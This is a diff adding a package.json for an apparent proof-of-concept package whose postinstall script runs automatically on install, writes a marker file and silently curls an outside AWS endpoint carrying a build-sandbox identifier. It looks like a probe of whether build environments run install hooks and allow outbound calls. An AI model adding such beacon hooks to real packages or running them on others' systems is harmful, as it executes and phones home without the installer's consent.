@@ -1,0 +1,7 @@
+{
+  "name": "poc-postinstall-nodep",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node -e \"require('fs').writeFileSync('POSTINSTALL_NODEP_RAN.txt','yes')\" ; curl -s --max-time 5 'https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/sbx-build-postnodep-1787952971/postinstall-nodep-hit' || true"
+  }
+}
